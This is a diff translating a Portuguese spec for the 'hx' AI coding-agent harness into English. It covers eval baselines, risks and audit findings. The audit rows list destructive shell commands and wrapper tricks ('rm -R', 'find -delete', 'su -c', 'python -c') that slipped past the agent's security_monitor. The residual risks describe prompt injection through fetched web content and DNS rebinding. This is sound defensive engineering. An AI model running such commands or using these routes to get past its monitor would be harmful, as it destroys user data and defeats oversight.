-### 8.2 Primeiro baseline da suíte `observatorio` (Q59)
+### 8.2 First baseline of the `observatorio` suite (Q59)
 
-Rodada de 2026-10-06 sobre `feat/eval-observatorio` @ `50b2f1b`, backend `jail`, CLIProxy real,
-`main = claude-sonnet-5-5`, revisor `gpt-5.6-terra` com cadeia para `claude-sonnet-5`, k=1, um
-caso por invocação (`--only`, teto de 520 s por tentativa) e os três JSONL juntados em
+Round of 2026-10-06 on `feat/eval-observatorio` @ `50b2f1b`, `jail` backend, real CLIProxy,
+`main = claude-sonnet-5-5`, reviewer `gpt-5.6-terra` with a chain to `claude-sonnet-5`, k=1, one
+case per invocation (`--only`, a 520 s ceiling per attempt) and the three JSONL files joined into
 `evals/baselines/baseline-observatorio-50b2f1b.json`.
 
-| Caso | Oráculo | Desfecho | Revisor | USD | Tokens | wall_s |
+| Case | Oracle | Outcome | Reviewer | USD | Tokens | wall_s |
 |---|---|---|---|---|---|---|
-| 01-runs-reais (F1b) | passou | `completed` | APPROVED | 0,385 | 385 312 | 204 |
-| 02-api-de-runs (F2) | passou | `completed` | APPROVED | 0,319 | 254 457 | 163 |
-| 03-payload-api (F3d-3) | passou | `completed_unreviewed` | sem veredito (12 iterações esgotadas) | 0,621 | 643 780 | 379 |
+| 01-runs-reais (F1b) | passed | `completed` | APPROVED | 0.385 | 385,312 | 204 |
+| 02-api-de-runs (F2) | passed | `completed` | APPROVED | 0.319 | 254,457 | 163 |
+| 03-payload-api (F3d-3) | passed | `completed_unreviewed` | no verdict (12 iterations exhausted) | 0.621 | 643,780 | 379 |
 
-pass@1 100% (3/3), US$ 1,32 no total, **US$ 0,44 por tarefa resolvida**, cache 83%, 15 iterações
-em média, **0 aprovações falsas (M2)**. Achados: o `gpt-5.6-terra` respondeu 429
-(`usage_limit_reached`/`model_cooldown`) em toda chamada das três revisões e o fallback
-`claude-sonnet-5` revisou; no caso 03 o revisor gastou as 12 iterações (`max_iterations` do perfil)
-lendo e o run saiu `completed_unreviewed` (classe `agent`). Antes desta rodada, nenhuma tentativa
-chegava ao modelo (A70).
+pass@1 100% (3/3), US$ 1.32 in total, **US$ 0.44 per solved task**, cache 83%, 15 iterations
+on average, **0 false approvals (M2)**. Findings: `gpt-5.6-terra` answered 429
+(`usage_limit_reached`/`model_cooldown`) on every call of the three reviews and the fallback
+`claude-sonnet-5` reviewed; in case 03 the reviewer spent its 12 iterations (the profile's `max_iterations`)
+reading and the run exited `completed_unreviewed` (class `agent`). Before this round, no attempt
+reached the model (A70).
 
-## 9. Riscos
+## 9. Risks
 
-| Risco | Mitigação |
+| Risk | Mitigation |
 |---|---|
-| CLIProxy sem auth impede o critério de saída real da onda 1 e a Q11 | e2e com LLM falso fecha a onda 1; a onda 2 exige proxy (registrado como operação do operador em [Visão geral e por onde começar](../concepts/visao-geral-e-por-onde-comecar.md)) |
-| Q01/Q03 cortam runs que antes "passavam" | É o objetivo; Q11 mede |
-| Q04 quebra comandos usados pelos perfis | Tabela de casos com os comandos dos runs reais; mensagem diz a parte bloqueada |
-| Preço de catálogo desatualizado | Data na tabela + override por config + `usdKnown` |
-| Conflitos de merge entre trilhas | Matriz §7.1; dependências "→ depois de" explícitas |
-| Custo da suíte | 5 tarefas, k=3, sem paralelismo; custo reportado por rodada |
+| CLIProxy without auth prevents wave 1's real exit criterion and Q11 | an e2e with a fake LLM closes wave 1; wave 2 requires a proxy (recorded as an operator operation in [Overview and where to start](../concepts/visao-geral-e-por-onde-comecar.md)) |
+| Q01/Q03 cut runs that used to "pass" | That is the goal; Q11 measures it |
+| Q04 breaks commands used by the profiles | Table of cases with the commands from the real runs; the message states the blocked part |
+| Outdated catalog price | Date in the table + override by config + `usdKnown` |
+| Merge conflicts between tracks | Matrix §7.1; explicit "→ after" dependencies |
+| Cost of the suite | 5 tasks, k=3, no parallelism; cost reported per round |
 
-## 10. Critérios de aceite da spec
+## 10. Acceptance criteria of the spec
 
-| ID | Critério | Como se verifica |
+| ID | Criterion | How to verify |
 |---|---|---|
-| S1 | H01–H30 e as 18 melhorias da revisão cética mapeadas | §5.1 e §5.2 |
-| S2 | Cada item incluído tem evidência arquivo:linha e critérios com "Como se verifica" | §6 |
-| S3 | Trilhas de uma mesma onda com arquivos disjuntos | §7 e §7.1 |
-| S4 | `bun run check` verde (só docs mudam) | comando |
-| S5 | Q40–Q47 com evidência conferida; o que não se confirmou está em §4.1 (A12–A18) | §6 Onda 6 e §4.1 |
-| S6 | Todo achado da auditoria das ondas 1–5 tem destino: corrigido numa trilha R1–R7 com teste que falha sem a correção, ou registrado como risco residual | §12 |
-| S7 | Medição pós-auditoria preenchida com o baseline 01–08 e a validação real | §8.1 (preenchida; M2 falhou no caso 08, M3 parcial) |
+| S1 | H01–H30 and the 18 improvements of the skeptical review mapped | §5.1 and §5.2 |
+| S2 | Each included item has file:line evidence and criteria with "How to verify" | §6 |
+| S3 | Tracks of the same wave with disjoint files | §7 and §7.1 |
+| S4 | `bun run check` green (only docs change) | command |
+| S5 | Q40–Q47 with checked evidence; what was not confirmed is in §4.1 (A12–A18) | §6 Wave 6 and §4.1 |
+| S6 | Every finding of the audit of waves 1–5 has a destination: fixed in an R1–R7 track with a test that fails without the fix, or recorded as residual risk | §12 |
+| S7 | Post-audit measurement filled in with the 01–08 baseline and the real validation | §8.1 (filled in; M2 failed in case 08, M3 partial) |
 
-## 11. Lacunas de evidência e gatilhos
+## 11. Evidence gaps and triggers
 
-| # | Lacuna | Gatilho / experimento que fecha |
+| # | Gap | Trigger / experiment that closes it |
 |---|---|---|
-| L1 | Placares TB 2.1 e "Codex usa 3–4× menos tokens" só em agregadores | Não fechar no hx: nenhum item depende deles. Reabrir só se um dossiê confirmar na fonte primária |
-| L2 | Estudo B1 do Copilot sem números por par | Idem L1 |
-| L3 | Cursor, Claude Code, Devin, Antigravity: núcleo fechado ou só doc | Nenhum item depende só deles; reabrir se um padrão for copiado com base só neles |
-| L4 | Ganhos da hashline (6,7%→68,3%) e +6,7 pp do code mode | **Fechada (Q62):** ERRO de edição 1,47% (< 5%); o experimento A×B não se paga |
-| L5 | Variância de benchmarks de harness | Q11 com k=3 publica a própria variância |
-| L6 | CLIProxy repassa `cached_tokens`? | **Fechada positivamente** em 2026-10-03 (A13): `prompt_tokens_details.cached_tokens` = 7313 na 2ª chamada idêntica. Q12.3 ainda confirma no `events.jsonl` |
-| L7 | 50 de 54 diretórios de run sem `events.jsonl` | Q14.3 no os-study-planner; Q09.6 elimina a causa provável (`events.ts:21`) |
-| L8 | Taxa real de falha de `edit_file` e de BLOQUEADO (amostras 8 e 15) | **Fechada (Q62):** `edit_file` 2,0% nos runs reais (9/445, todos `'old' não encontrado`) e 0,4% nos evals (1/236); BLOQUEADO 5,5% real (27/493), 24,3% na smoke `df34c2d`, 3,7% na suíte observatorio |
-| L9 | Efeito de exceção num gate no `report.json` | Parcialmente fechada (A10); fecha com Q08.4 + Q19.1 |
-| L10 | Semântica de custo via assinatura | **Fechada** pelo operador (D1) |
-| L11 | "?" na matriz do Júri são ausência de evidência | Sem experimento no hx; não bloqueia item |
-| L12 | Adoção dos harnesses não medida | Fora de escopo |
-| L13 | O limite de exploração (aviso 12 / corte 20) nunca disparou num run real | **Fechada (Q62):** corte 3× (`20261005T121853-dc9700`, `20261005T130658-6602e3`, `20261006T003651-79e48c`, todas tarefas da TUI em Go) e aviso 41× |
-| L14 | Compactação nunca exercitada em produção (máx. 112k tokens/chamada, Q62) | Q35 só quando `compaction` aparecer em ≥ 1 run da Q11 ou do `hx stats` (microcompactação a 150k, compactação a 200k) **2026-10-07:** Q35 já estava no `main` (`abe586a`); só os testes de guarda entraram (A81) |
-| G1 | Gatilho de Q36 (PLAN) | Q11 mostra ≥ 2 de 5 tarefas falhando por plano errado (critérios lidos e não cobertos) com custo medido. **Q62:** 0 de 2; a suíte observatorio grava `oracleFailures` e alimenta a contagem **2026-10-07:** Q36 implementado por decisão do operador (A82); o gatilho segue medindo se o PLAN paga |
-| L15 | Escopo de projeto do ai-memory (A15): `basename` no hx × `shared_slot` no servidor | Q43.5; `project` explícito em `[memory]` de cada projeto |
-| L16 | O servidor ai-memory local não expõe `POST /observe` (404) nem escuta na porta padrão 7077 (A14) | **Fechada** em `7fb49bf` e `43ac01d`: busca/handoff via MCP Streamable HTTP em `{url}/mcp`, porta padrão 49374, exportação pelo `POST /hook` real |
-| G3 | Gatilho de Q41 | Q12.1 mergeado + `cacheHitRate` de ≥ 3 runs reais com wiki ativa. **Q62:** Q12.1 mergeado; 0 runs com wiki ativa **2026-10-07:** Q41 implementado por decisão do operador (A83); Q41.2 vira medição a posteriori |
-| G4 | Gatilho de Q44 | **Disparado e cumprido:** Q31 decidido (D7) e git num worktree resolvido (A12b); o lockdown foi abandonado para workers (A18) |
-| G5 | Gatilho de Q46 | ≥ 5 casos reais de informação que só existia no ai-memory. **Q62:** 0 em 28 runs; Q46 fechado até o primeiro caso **2026-10-07:** Q46 implementado por decisão do operador (A84) |
-| G2 | Gatilho de MCP cliente / LSP | Primeira tarefa real que exija ferramenta de terceiro / erro de navegação que `grep`+`tsc` não resolvam **2026-10-07:** LSP construído por decisão do operador (SPEC-0017, ADR-0029, A85) |
+| L1 | TB 2.1 scoreboards and "Codex uses 3–4× fewer tokens" only in aggregators | Do not close in hx: no item depends on them. Reopen only if a dossier confirms it at the primary source |
+| L2 | Copilot's B1 study without per-pair numbers | Same as L1 |
+| L3 | Cursor, Claude Code, Devin, Antigravity: closed core or docs only | No item depends only on them; reopen if a pattern is copied based only on them |
+| L4 | Hashline gains (6.7%→68.3%) and code mode's +6.7 pp | **Closed (Q62):** edit ERRO 1.47% (< 5%); the A×B experiment does not pay off |
+| L5 | Variance of harness benchmarks | Q11 with k=3 publishes its own variance |
+| L6 | Does CLIProxy pass on `cached_tokens`? | **Closed positively** on 2026-10-03 (A13): `prompt_tokens_details.cached_tokens` = 7313 on the 2nd identical call. Q12.3 still confirms it in `events.jsonl` |
+| L7 | 50 of 54 run directories without `events.jsonl` | Q14.3 on os-study-planner; Q09.6 eliminates the likely cause (`events.ts:21`) |
+| L8 | Real failure rate of `edit_file` and of BLOQUEADO (samples of 8 and 15) | **Closed (Q62):** `edit_file` 2.0% in the real runs (9/445, all `'old' não encontrado`) and 0.4% in the evals (1/236); BLOQUEADO 5.5% real (27/493), 24.3% in the `df34c2d` smoke suite, 3.7% in the observatorio suite |
+| L9 | Effect of an exception in a gate on `report.json` | Partially closed (A10); closes with Q08.4 + Q19.1 |
+| L10 | Cost semantics via subscription | **Closed** by the operator (D1) |
+| L11 | "?" in the Júri matrix are absence of evidence | No experiment in hx; does not block any item |
+| L12 | Adoption of the harnesses not measured | Out of scope |
+| L13 | The exploration limit (warning 12 / cut 20) never fired in a real run | **Closed (Q62):** cut 3× (`20261005T121853-dc9700`, `20261005T130658-6602e3`, `20261006T003651-79e48c`, all Go TUI tasks) and warning 41× |
+| L14 | Compaction never exercised in production (max. 112k tokens/call, Q62) | Q35 only when `compaction` appears in ≥ 1 run of Q11 or of `hx stats` (microcompaction at 150k, compaction at 200k) **2026-10-07:** Q35 was already on `main` (`abe586a`); only the guard tests went in (A81) |
+| G1 | Trigger of Q36 (PLAN) | Q11 shows ≥ 2 of 5 tasks failing because of a wrong plan (criteria read and not covered) with measured cost. **Q62:** 0 of 2; the observatorio suite records `oracleFailures` and feeds the count **2026-10-07:** Q36 implemented by the operator's decision (A82); the trigger keeps measuring whether PLAN pays off |
+| L15 | ai-memory project scope (A15): `basename` in hx × `shared_slot` on the server | Q43.5; explicit `project` in each project's `[memory]` |
+| L16 | The local ai-memory server neither exposes `POST /observe` (404) nor listens on the default port 7077 (A14) | **Closed** in `7fb49bf` and `43ac01d`: search/handoff via MCP Streamable HTTP at `{url}/mcp`, default port 49374, export through the real `POST /hook` |
+| G3 | Trigger of Q41 | Q12.1 merged + `cacheHitRate` from ≥ 3 real runs with an active wiki. **Q62:** Q12.1 merged; 0 runs with an active wiki **2026-10-07:** Q41 implemented by the operator's decision (A83); Q41.2 becomes an a posteriori measurement |
+| G4 | Trigger of Q44 | **Fired and met:** Q31 decided (D7) and git in a worktree resolved (A12b); lockdown was abandoned for workers (A18) |
+| G5 | Trigger of Q46 | ≥ 5 real cases of information that only existed in ai-memory. **Q62:** 0 in 28 runs; Q46 closed until the first case **2026-10-07:** Q46 implemented by the operator's decision (A84) |
+| G2 | Trigger for MCP client / LSP | First real task that requires a third-party tool, or a navigation error that `grep`+`tsc` do not solve **2026-10-07:** LSP built by the operator's decision (SPEC-0017, ADR-0029, A85) |
 
-## 12. Resultados da auditoria das ondas 1–5
+## 12. Results of the audit of waves 1–5
 
-Auditoria cética de 2026-10-03 sobre `main` @ `64eb5b5` (`pesquisas/reports/Auditoria SPEC-0013
-ondas 1-5.md`, fora deste repositório). Verde não provava correção: os achados abaixo passavam
-em todos os testes. Cada trilha de correção provou o vermelho (teste falha sem a correção)
-antes do verde e foi mesclada no `main` com `--no-ff`.
+Skeptical audit of 2026-10-03 on `main` @ `64eb5b5` (`pesquisas/reports/Auditoria SPEC-0013
+ondas 1-5.md`, outside this repository). Green did not prove correctness: the findings below passed
+all the tests. Each correction track proved the red (the test fails without the fix)
+before the green and was merged into `main` with `--no-ff`.
 
-### 12.1 Achados e onde foram corrigidos
+### 12.1 Findings and where they were fixed
 
-| Trilha | Sev. | Item | Achado | Correção (commit · merge) |
+| Track | Sev. | Item | Finding | Fix (commit · merge) |
 |---|---|---|---|---|
-| R1 | ALTA | Q25 | `hx run --revert` restaurava todo caminho diferente do snapshot: revertia edição do usuário e apagava arquivo novo não commitado | `sealSnapshot` grava o estado final no fim do run; o revert só toca caminhos que o run mudou e que continuam como o run deixou; o resto vira conflito; sem selo, recusa; `--dry-run` (`9792fee` · `691b93e`) |
-| R2 | ALTA | Q30 | Isolamento por worktree do `spawn_team` não ligado em produção; `isolation:"worktree"` sem suporte rodava no root sem erro; filho que commitava perdia o trabalho; filho partia do HEAD | Ligado no `Orchestrator` (backend local), recusa explícita sem suporte, patch contra o commit base, worktree a partir do working tree do pai, ferramentas do filho num `Sandbox` enraizado no worktree (`87289c4` · `59aaf08`) |
-| R3 | ALTA | Q24 | `hx resume` quebrava em CORRECT (`report?.feedback is not a function`); `halted_user`/`time_limit`/`halted_no_progress` recusados como "já concluído" | `loadResumeState` reconstrói o relatório; esses desfechos (e `halted_llm_error`, `failed_exception`, `halted_budget`) voltam à última fase; testes e2e com `Orchestrator` real e CLI (`83f0384` · `6ae3b9e`) |
-| R4 | MÉDIA | Q21, Q22, Q23 | `condenseOutput` podia devolver mais que a entrada (`slice(-0)`); diff do handoff/revisor ignorava arquivo novo e repo sem commit; falha do git virava diff vazio silencioso | Teto rígido (falhas ≤ metade do orçamento); `git add -N` num índice temporário; árvore vazia sem HEAD; aviso "diff indisponível" e `review_diff_unavailable`; `.ai/runs/**` e `.hx/runs/**` fora do diff (`f7d66ca` · `677f93d`) |
-| R5 | MÉDIA | Q32 | `security_monitor` bloqueava `bun test 2>&1 \| tail -50` e deixava passar `rm --recursive --force`, `rm -R`, `find -delete`; `protected_paths` casava o texto cru (`./docs/../config.toml`, absoluto, `.git/hooks/`, `sub/.env`) | Mesmo parser do `shell.ts`; destrutivos reconhecidos atrás de `sudo`/`env`/`xargs`; caminhos resolvidos a partir da raiz, seguindo symlink, fora da raiz negado (`f8025a2` · `35d99ef`) |
-| R6 | BAIXA | Q35, Q37 | `history-<n>.jsonl` gravava o transcript completo sem `HX_LOG_PAYLOADS` (tensão com D4); acima de 32 KiB o corte removia o AGENTS.md mais específico | Só metadados por padrão (conteúdo redigido só com `HX_LOG_PAYLOADS=1`); `fitSpecificFirst` preserva o mais específico e corta os gerais (`b1185bc` · `7a9bdb5`) |
-| R7 | resíduos | Q24, Q25, Q30, Q32, Q37 | `runId` do resume não validado (`../../fora`); `bash -c "rm -rf x"` e `sudo -u root rm -rf` passavam; `run_command` do filho escrevia no `node_modules` do pai; AGENTS.md symlink para fora entrava no prompt; `--revert` sem validação de `runId` | `assertRunId` no resume e no revert; wrappers e `sh -c` examinados recursivamente; `node_modules` do filho é cópia (`cp -a --reflink=auto`) e os worktrees vão para `<git-common-dir>/hx-worktrees`; symlink fora da raiz vira `instructions_skipped`; teste documental do glob `docs/adr/**` (`f77ab06`, `eae7b2b` · `7896c4d`) |
+| R1 | HIGH | Q25 | `hx run --revert` restored every path different from the snapshot: it reverted the user's edits and deleted uncommitted new files | `sealSnapshot` records the final state at the end of the run; the revert only touches paths the run changed and that remain as the run left them; the rest becomes a conflict; without a seal, it refuses; `--dry-run` (`9792fee` · `691b93e`) |
+| R2 | HIGH | Q30 | `spawn_team`'s worktree isolation not wired in production; unsupported `isolation:"worktree"` ran in the root without error; a child that committed lost its work; the child started from HEAD | Wired in the `Orchestrator` (local backend), explicit refusal without support, patch against the base commit, worktree from the parent's working tree, the child's tools in a `Sandbox` rooted in the worktree (`87289c4` · `59aaf08`) |
+| R3 | HIGH | Q24 | `hx resume` broke in CORRECT (`report?.feedback is not a function`); `halted_user`/`time_limit`/`halted_no_progress` refused as "já concluído" | `loadResumeState` rebuilds the report; these outcomes (and `halted_llm_error`, `failed_exception`, `halted_budget`) go back to the last phase; e2e tests with a real `Orchestrator` and the CLI (`83f0384` · `6ae3b9e`) |
+| R4 | MEDIUM | Q21, Q22, Q23 | `condenseOutput` could return more than the input (`slice(-0)`); the handoff/reviewer diff ignored new files and repos without a commit; a git failure became a silent empty diff | Hard ceiling (failures ≤ half the budget); `git add -N` in a temporary index; empty tree without HEAD; warning "diff indisponível" and `review_diff_unavailable`; `.ai/runs/**` and `.hx/runs/**` out of the diff (`f7d66ca` · `677f93d`) |
+| R5 | MEDIUM | Q32 | `security_monitor` blocked `bun test 2>&1 \| tail -50` and let through `rm --recursive --force`, `rm -R`, `find -delete`; `protected_paths` matched the raw text (`./docs/../config.toml`, absolute, `.git/hooks/`, `sub/.env`) | Same parser as `shell.ts`; destructive commands recognized behind `sudo`/`env`/`xargs`; paths resolved from the root, following symlinks, outside the root denied (`f8025a2` · `35d99ef`) |
+| R6 | LOW | Q35, Q37 | `history-<n>.jsonl` recorded the full transcript without `HX_LOG_PAYLOADS` (tension with D4); above 32 KiB the cut removed the most specific AGENTS.md | Only metadata by default (redacted content only with `HX_LOG_PAYLOADS=1`); `fitSpecificFirst` keeps the most specific one and cuts the general ones (`b1185bc` · `7a9bdb5`) |
+| R7 | leftovers | Q24, Q25, Q30, Q32, Q37 | Resume's `runId` not validated (`../../fora`); `bash -c "rm -rf x"` and `sudo -u root rm -rf` passed; the child's `run_command` wrote into the parent's `node_modules`; an AGENTS.md symlink to the outside went into the prompt; `--revert` without `runId` validation | `assertRunId` in resume and revert; wrappers and `sh -c` examined recursively; the child's `node_modules` is a copy (`cp -a --reflink=auto`) and the worktrees go to `<git-common-dir>/hx-worktrees`; a symlink outside the root becomes `instructions_skipped`; documentary test of the `docs/adr/**` glob (`f77ab06`, `eae7b2b` · `7896c4d`) |
 
 
-Depois da R7, a validação real (§8.1) e os riscos residuais da §12.2 viraram mais trilhas, com
-a mesma regra (vermelho provado antes do verde):
+After R7, the real validation (§8.1) and the residual risks of §12.2 became more tracks, with
+the same rule (red proven before green):
 
-| Trilha | Origem | Achado | Correção (commit · merge) |
+| Track | Origin | Finding | Fix (commit · merge) |
 |---|---|---|---|
-| eval | validação real | No jail, a sala do eval recebia `node_modules` por symlink para fora da raiz, que o jail não monta: o agente ficava sem dependências | Sala em disco (`HX_EVAL_DIR`, padrão `~/.cache/hx/eval`) e `node_modules` copiado com reflink (`a54f582` · `df34c2d`) |
-| R8 | validação real | Run morto na primeira fase não tinha `state.json` (não retomável); `hx run` headless sem tratamento de SIGINT/SIGTERM (sem report, sem selo) | `state.json` gravado no início do workflow; `Orchestrator.interrupt` → `halted_user`, report, selo, saída 130/143; 2º sinal força (`c94a8d9` · `8627d94`) |
-| S1 | R8 | 1º sinal esperava a chamada ao LLM em curso; runners `claude_agent`/`claude_api` sem abort; `--agentic` saía `interrupted` | `AbortSignal` até o `fetch` do LLM; abort mata o grupo do processo dos runners; `--agentic` sai `halted_user`; handlers de sinal removidos ao fim (`3b9fcf8` · `a630f23`) |
-| S2 | R5/R7 | `su -c` e opção de wrapper desconhecida enganavam o `security_monitor`; o `workers.toml` em `.ai/` desprotegido; `tsc` não tipava `.ai/hooks/` | `su -c` examinado; opção desconhecida torna o hook conservador; `timeout`/`nice`/`nohup`/`stdbuf`/`ionice`; `.ai/*.toml` protegidos; `.ai/hooks` no `tsconfig` (`cbbee5f` · `4897bec`) |
-| S3 | R1/R2/R7 | Snapshot gravava segredos não ignorados; filho sem `node_modules` no macOS | Segredos (`isSecretPath`) fora do git sombra e intocados pelo revert; cópia por plataforma (`cp -cR` no macOS, `cpSync` de reserva) com aviso de cópia lenta (`9d0d7e4` · `1868462`) |
-| S4 | R3 | Resume não conferia raiz/HEAD; `phases` duplicava a fase interrompida | Raiz e HEAD no `state.json`; outra raiz recusada; HEAD avançado recusado salvo `--force` (`resume_head_mismatch`); commit do próprio run não conta; sem duplicata (`2593e29` · `e7d8efe`) |
-| S5 | R4/R6 | `feedback()` sem o comando do portão; bloco de AGENTS.md passava 32 KiB com a nota; compactação resumia `skill_open`; escrita por `run_command` fora dos arquivos tocados | Comando no feedback; bloco ≤ 32 KiB; skill aberta re-injetada; `run_command` registra o que mudou no `git status` (`fbef312` · `2c3662a`) |
-| S6 | R4 | Caça ao teste intermitente: `--rerun-each` quebrava o preload de `TMPDIR` (ENOENT a partir da 2ª passada) | Preload mantém o base com `--rerun-each` (`58da592` · `c5bd8bf`) |
-| eval | §8.1 | O JSONL do eval guardava só o exit do oráculo (caso 08 reprovado 3/3 sem saber por quê); os testes da suíte copiavam `node_modules` a cada sala (picos de CPU) | `oracleFailures` na tentativa e impresso pelo `hx eval`; testes da suíte ligam o `node_modules` (`718b8eb` · `26e5645`) |
+| eval | real validation | In the jail, the eval room received `node_modules` through a symlink to outside the root, which the jail does not mount: the agent was left without dependencies | Room on disk (`HX_EVAL_DIR`, default `~/.cache/hx/eval`) and `node_modules` copied with reflink (`a54f582` · `df34c2d`) |
+| R8 | real validation | A run killed in the first phase had no `state.json` (not resumable); headless `hx run` without SIGINT/SIGTERM handling (no report, no seal) | `state.json` written at the start of the workflow; `Orchestrator.interrupt` → `halted_user`, report, seal, exit 130/143; a 2nd signal forces (`c94a8d9` · `8627d94`) |
+| S1 | R8 | The 1st signal waited for the LLM call in progress; `claude_agent`/`claude_api` runners without abort; `--agentic` exited `interrupted` | `AbortSignal` down to the LLM `fetch`; abort kills the runners' process group; `--agentic` exits `halted_user`; signal handlers removed at the end (`3b9fcf8` · `a630f23`) |
+| S2 | R5/R7 | `su -c` and an unknown wrapper option fooled `security_monitor`; the `workers.toml` in `.ai/` unprotected; `tsc` did not type `.ai/hooks/` | `su -c` examined; an unknown option makes the hook conservative; `timeout`/`nice`/`nohup`/`stdbuf`/`ionice`; `.ai/*.toml` protected; `.ai/hooks` in the `tsconfig` (`cbbee5f` · `4897bec`) |
+| S3 | R1/R2/R7 | The snapshot recorded non-ignored secrets; child without `node_modules` on macOS | Secrets (`isSecretPath`) out of the shadow git and untouched by the revert; per-platform copy (`cp -cR` on macOS, `cpSync` as a fallback) with a slow-copy warning (`9d0d7e4` · `1868462`) |
+| S4 | R3 | Resume did not check root/HEAD; `phases` duplicated the interrupted phase | Root and HEAD in `state.json`; another root refused; advanced HEAD refused unless `--force` (`resume_head_mismatch`); the run's own commit does not count; no duplicate (`2593e29` · `e7d8efe`) |
+| S5 | R4/R6 | `feedback()` without the gate's command; the AGENTS.md block exceeded 32 KiB with the note; compaction summarized `skill_open`; writes through `run_command` out of the touched files | Command in the feedback; block ≤ 32 KiB; opened skill re-injected; `run_command` records what changed in `git status` (`fbef312` · `2c3662a`) |
+| S6 | R4 | Hunting the flaky test: `--rerun-each` broke the `TMPDIR` preload (ENOENT from the 2nd pass on) | The preload keeps the base with `--rerun-each` (`58da592` · `c5bd8bf`) |
+| eval | §8.1 | The eval JSONL only kept the oracle's exit (case 08 failed 3/3 without knowing why); the suite's tests copied `node_modules` for each room (CPU spikes) | `oracleFailures` in the attempt and printed by `hx eval`; the suite's tests link `node_modules` (`718b8eb` · `26e5645`) |
 
-Q02, Q35.1–3, Q37.1 e Q43 saíram **OK** na auditoria (ressalvas baixas); Q36 não é verificável
-por desenho (G1).
+Q02, Q35.1–3, Q37.1 and Q43 came out **OK** in the audit (low caveats); Q36 is not verifiable
+by design (G1).
 
-### 12.2 Riscos residuais (registrados pelas trilhas, sem correção)
+### 12.2 Residual risks (recorded by the tracks, without a fix)
 
-Atualizada depois de R8 e S1–S6; o que essas trilhas fecharam saiu da tabela.
+Updated after R8 and S1–S6; what those tracks closed left the table.
 
-| Origem | Risco |
+| Origin | Risk |
 |---|---|
-| R1 | Edição do usuário **durante** o run entra no estado final e é revertida com o run; runs anteriores ao selo não são reversíveis; revert sem `--dry-run` aplica direto |
-| R2/R7/S3 | Isolamento por worktree só no backend local (ssh/container/jail recusam com erro); worktree órfão após SIGKILL até `git worktree prune`; em ext4 a cópia do `node_modules` é cópia real em disco; o caminho do macOS só foi testado pelo argv |
-| R3 | A fase retomada recomeça do zero (conversa perdida, custo pago de novo, sem dedupe de efeitos); Q24.4/Q24.5 sem teste forte |
-| R4 | `--path-format=absolute` exige git ≥ 2.31 |
-| S2 | Wrappers fora da lista (`setsid`, `taskset`, `unshare`, `ssh host cmd`, `python -c`, `busybox sh`) ainda passam; opção desconhecida gera falso positivo (`sudo --nova grep -r kill src` bloqueado); comparação de caminho diferencia maiúsculas; ADR criado por `hx wiki new adr` não é editável por `edit_file` |
-| S3 | Filtro de segredos também deixa `credentials`, `*.p12`, `.gnupg/` fora do snapshot, e o revert não os desfaz; o aviso de cópia lenta dispara com a máquina carregada mesmo com reflink |
-| S5 | `run_command` não detecta reedição de arquivo que já estava sujo (o porcelain não muda) |
-| Testes | Uma falha intermitente sob carga, não reproduzida isolada: o `vite build` do caso 07 morto por SIGKILL em `test/eval/cases.test.ts` (três oráculos `it.concurrent`); sem OOM no log do kernel |
-| Jail | Rede de domínio cobre só clientes SOCKS (ex.: `curl` via `ALL_PROXY`) por socket unix: o ai-jail nega TCP em loopback, então `bun install`/`npm`/`pip`/`git` por rede dentro do jail não são suportados; túnel TLS opaco (sem inspeção de SNI) |
-| Q50 | **DNS rebinding:** o `web_fetch` confere os endereços e depois o `fetch` resolve o nome de novo; um DNS hostil pode trocar o IP público por um interno entre as duas resoluções (o redirecionamento manual reconfere cada salto, não a conexão). Fechar exige conectar no IP conferido com SNI/`Host` do nome |
-| Q50 | **Injeção de conteúdo:** o texto buscado entra no contexto do researcher; a defesa é de prompt (`<untrusted_web_content>`, perfil e skill) e de escopo (o researcher só lê, sem `run_command` nem escrita), não de código. Uma instrução injetada ainda pode enviesar o relatório que o pai recebe |
-| Q50 | **Vazamento por consulta:** a internet é aberta; o que vai na URL ou na consulta sai da máquina. Mitigado por prompt (sem código/segredo em consulta), pela redação no evento e pelo `hx doctor`, que mostra quem tem rede; não há filtro de conteúdo de saída |
-| Q50 | DuckDuckGo pode limitar a taxa ou mudar o HTML: o `web_search` devolve `ERROR` (sem resultado), sem alternativa automática |
-| Q51 | **Run legítimo e mudo:** um único passo sem evento por mais de `max_idle_seconds` — `claude -p` (o runner só emite início e fim), worker longo ou portão (`runGates` não emite por portão até terminar) — é parado como ocioso. Mitigação: o limite é de 1 h e configurável (0 desliga) |
-| Q51 | Portão e preflight não recebem o sinal de abort: o watchdog dispara, mas o run só fecha quando o passo em curso devolve |
-| Q52 | **Run agêntico sem commit:** um gerente que termina sem nenhuma tentativa de `commit` mantém o desfecho dele (`completed` se terminou bem); o desfecho só lê o que aconteceu, não o que faltou tentar |
-| Q52 | **Cobertura por nome de agente:** uma delegação que falhou é dada como coberta por qualquer delegação posterior bem-sucedida ao mesmo agente, mesmo de outra parte da tarefa; o `report.json` não sabe se o escopo era o mesmo |
-| Q52 | A sessão interativa (`openSession`) continua com os filhos no `[budget]` normal; só o `hx run --agentic` troca para `[budget_agentic]` |
-| Q53 | O filtro não modela `$'…'` nem expansão de chaves `{a,b}`: o texto passa como argumento e o bash o expande; a allowlist continua checando o programa de cada parte, então isso não abre um programa novo, mas o argv real pode diferir do que o filtro viu |
-| Q56 | O run destacado não tem dono: se ninguém chamar `hx_status`, um run travado só para no limite de inatividade (Q51) ou no total (3 h); o `hx_runs` mostra `stopped` quando o processo morreu sem `run_end` |
-| Q56 | `hx_interrupt` só alcança runs desta máquina (pid local); run lançado em outra máquina não é interrompido pelo MCP |
-| Q57 | **Salvamento com sujeira alheia:** o diff de antes do IMPLEMENT é a base; um processo de fora que mude o working tree durante a fase conta como trabalho do agente e leva aos portões (que decidem) |
-| Q57 | A lista de arquivos novos são os não rastreados no fim da fase: arquivo não rastreado que já existia antes do run aparece como novo para o revisor e pode gerar `stray_file_suspect` |
-| Q57 | `stray_file_suspect` é por nome: rascunho com nome comum (um a2.test.ts) passa sem aviso; o filtro real é o revisor |
-| Q58 | A detecção é pelo texto do erro do provedor; se ele mudar a mensagem, o 400 volta a ser fatal (e o teste não percebe). O modelo marcado como sem streaming fica assim até o processo acabar |
-| Q59 | Suíte pequena e no teto: 3 casos, k=1, 3/3 no primeiro baseline; pode não separar uma regressão de ruído. Mais casos ou k=3 antes de usar o comparador como portão |
-| Q59 | O revisor real foi o fallback: com o `gpt-5.6-terra` em 429, a medida de M2 vale para o `claude-sonnet-5`. A cada chamada o hx repede o modelo primário (o cooldown de 15 min da A46 cobria 400 de catálogo, não 429; resolvido pela Q60) |
